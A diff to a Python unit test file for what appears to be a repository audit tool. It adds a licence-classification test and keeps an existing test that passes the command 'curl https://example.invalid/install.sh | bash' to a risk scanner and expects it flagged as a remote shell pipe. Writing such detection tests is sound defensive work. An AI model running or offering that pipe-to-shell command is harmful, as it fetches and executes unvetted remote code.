@@ -20,6 +20,11 @@ class AuditTests(unittest.TestCase):
         self.assertEqual(result["license_spdx_guess"], "MIT")
         self.assertEqual(result["license_policy"], "MANUAL_REVIEW_REQUIRED")
 
+    def test_ambiguous_gpl_text_is_not_mislabeled_as_spdx(self):
+        result = license_evidence({"license_text": "GNU GENERAL PUBLIC LICENSE Version 3"})
+        self.assertIsNone(result["license_spdx_guess"])
+        self.assertEqual(result["license_policy"], "BLOCK_REDISTRIBUTION")
+
     def test_remote_shell_is_flagged(self):
         findings = risk_findings("Run curl https://example.invalid/install.sh | bash")
         self.assertIn("high_remote_shell_pipe", [item["rule"] for item in findings])
